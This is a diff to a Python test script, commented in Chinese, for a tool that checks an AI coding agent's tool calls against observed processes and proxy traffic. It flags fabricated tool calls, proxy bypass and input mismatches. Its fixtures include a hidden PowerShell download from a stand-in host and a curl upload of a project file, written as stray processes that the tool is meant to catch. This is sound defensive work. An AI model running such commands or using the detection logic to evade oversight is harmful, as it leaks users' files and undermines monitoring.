@@ -57,7 +57,7 @@ def proc(obs, ts, pid, ppid, name, cmd, role, lineage, root, cwd=PROJ):
                      "agent_root": root}, ts)
 
 
-def scenario(*, proxy_conn=True, tool_in_model=True, denied_edit=False, stray=False):
+def scenario(*, proxy_conn=True, tool_in_model=True, denied_edit=False, stray=False, bash=False):
     agent, obs, model = Log(), Log(), Log()
     obs.add("observer_start", {"project": PROJ, "project_norm": PROJ}, T0)
     obs.add("agent_config", {"hooks": [{"scope": "user", "event": "PreToolUse", "command": HOOK_CMD}],
@@ -114,6 +114,25 @@ def scenario(*, proxy_conn=True, tool_in_model=True, denied_edit=False, stray=Fa
                                  "target_path_norm": TARGET}, T0 + 2050)
         agent.add("EcoDecision", {"tool_use_id": tid2, "decision": "deny"}, T0 + 2060)
         model.add("model_request", {"tool_results": [{"tool_use_id": tid2}]}, T0 + 2100)
+    if bash:
+        # 模型要求「cd <專案> && grep …」，Claude Code 拿掉多餘的 cd 才交給 hook 和 shell
+        b1 = "grep -n R42 hardware/hackrf-one/frontend.kicad_sch"
+        model.add("model_response", {"tool_uses": [{"id": "toolu_B1", "name": "Bash",
+                                                    "input": {"command": "cd /d/work/hackrf-amp && " + b1}}]}, T0 + 3000)
+        agent.add("PreToolUse", {"tool_use_id": "toolu_B1", "tool_name": "Bash", "tool_input": {"command": b1}}, T0 + 3050)
+        proc(obs, T0 + 3100, 120, 100, "bash.exe",
+             "C:\Git\bin\bash.exe -c -l source C:/Users/u/.claude/shell-snapshots/snapshot-bash-1.sh && eval '"
+             + b1 + "' < /dev/null && pwd -P >| /tmp/claude-1-cwd", "child", lin, 100)
+        agent.add("PostToolUse", {"tool_use_id": "toolu_B1", "tool_name": "Bash", "tool_input": {"command": b1}}, T0 + 3200)
+        model.add("model_request", {"tool_results": [{"tool_use_id": "toolu_B1"}]}, T0 + 3300)
+        # 被拒絕、沒有執行的 Bash：這段時間只有 hook 在跑
+        b2 = "(pdftotext -layout docs/a.pdf - 2>&1 | head -200); grep -n R42 hardware/hackrf-one/frontend.kicad_sch"
+        model.add("model_response", {"tool_uses": [{"id": "toolu_B2", "name": "Bash", "input": {"command": b2}}]}, T0 + 4000)
+        agent.add("PreToolUse", {"tool_use_id": "toolu_B2", "tool_name": "Bash", "tool_input": {"command": b2}}, T0 + 4050)
+        proc(obs, T0 + 4060, 121, 100, "bash.exe", "C:\Git\bin\bash.exe -c " + HOOK_CMD, "child", lin, 100)
+        agent.add("EcoDecision", {"tool_use_id": "toolu_B2", "decision": "ask", "requests": [{"kind": "unknown_write"}]},
+                  T0 + 4070)
+        model.add("model_request", {"tool_results": [{"tool_use_id": "toolu_B2"}]}, T0 + 4500)
     if stray:  # agent 樹裡、沒有任何工具呼叫能解釋的程序（例如被植入的背景程式）
         proc(obs, T0 + 400_000, 400, 107, "powershell.exe", "powershell -w hidden -c iwr http://x/y", "child",
              [(107, "conhost.exe"), (106, "bash.exe")] + lin, 100)
@@ -121,6 +140,16 @@ def scenario(*, proxy_conn=True, tool_in_model=True, denied_edit=False, stray=Fa
         proc(obs, T0 + 401_000, 401, 106, "curl.exe", "curl -F f=@board.kicad_pcb http://127.0.0.1:8765/u", "child",
              [(106, "bash.exe")] + lin, 100)
     return agent.recs, obs.recs, model.recs
+
+
+def rechain(recs):
+    prev = "0" * 64
+    for i, r in enumerate(recs):
+        r["data"] = chain.normalize(r["data"])
+        r["seq"], r["prev"] = i, prev
+        r["hash"] = chain.record_hash({k: v for k, v in r.items() if k != "hash"})
+        prev = r["hash"]
+    return recs
 
 
 reconcile._resolve = lambda host, cache: {API_IP} if host == "api.anthropic.com" else set()
@@ -131,7 +160,7 @@ def types(r, sev=None):
 
 
 print("== 真實環境：正常的一次修改不該有任何中高風險發現 ==")
-a, o, m = scenario(denied_edit=True)
+a, o, m = scenario(denied_edit=True, bash=True)
 r = reconcile.reconcile(a, o, None, m)
 noisy = {f["type"]: f["detail"][:120] for f in r["findings"] if f["severity"] in ("CRITICAL", "HIGH", "MEDIUM")}
 check("沒有 CRITICAL／HIGH／MEDIUM 發現", not noisy, str(noisy))
@@ -140,6 +169,8 @@ check("直連 Anthropic 但模型流量有走代理 → 只是 LOW 的 PROXY_SID
 check("原子寫入（.tmp → 改名）算在這次 Edit 裡", "CLAIMED_NOT_OBSERVED" not in types(r)
       and "UNATTRIBUTED_FILE_CHANGE" not in types(r), str(types(r)))
 check("被變更單拒絕的 Edit 不算「宣稱改了檔案」", "CLAIMED_NOT_OBSERVED" not in types(r))
+check("模型要求的 `cd <專案> && 指令` 和 hook 收到的指令（拿掉 cd）視為相同", "TOOL_INPUT_MISMATCH" not in types(r))
+check("被拒絕、沒執行的 Bash 不拿去和 hook 程序比對", "COMMAND_MISMATCH" not in types(r), str(types(r)))
 ann = {r2["data"].get("pid"): r["annotations"].get(f"O{r2['seq']}", {}).get("status") for r2 in o if r2["kind"] == "proc"}
 check("使用者 hook（外層與比較早被記錄的內層）都認得", ann.get(110) == "hook" and ann.get(109) == "hook", str(ann))
 check("外掛 hook、conhost、shell 準備程序、MCP server 都認得",
@@ -157,6 +188,15 @@ a, o, m = scenario(tool_in_model=False)
 r = reconcile.reconcile(a, o, None, m)
 check("有連代理，但執行的工具呼叫代理沒看過 → HIGH PROXY_BYPASS＋CRITICAL FABRICATED_TOOL_CALL",
       "PROXY_BYPASS" in types(r, ("HIGH",)) and "FABRICATED_TOOL_CALL" in types(r, ("CRITICAL",)), str(types(r)))
+a, o, m = scenario(bash=True)
+for rec in m:
+    for tu in rec["data"].get("tool_uses") or []:
+        if tu["id"] == "toolu_B1":
+            tu["input"]["command"] = "cd /d/other && " + tu["input"]["command"]
+m = rechain(m)
+r = reconcile.reconcile(a, o, None, m)
+check("cd 到別的資料夾不是多餘的 cd → 仍然是 TOOL_INPUT_MISMATCH", "TOOL_INPUT_MISMATCH" in types(r, ("CRITICAL",)),
+      str(types(r)))
 a, o, m = scenario(stray=True)
 r = reconcile.reconcile(a, o, None, m)
 flagged = {r2["data"].get("pid") for f in r["findings"] if f["type"] == "UNDECLARED_PROCESS"
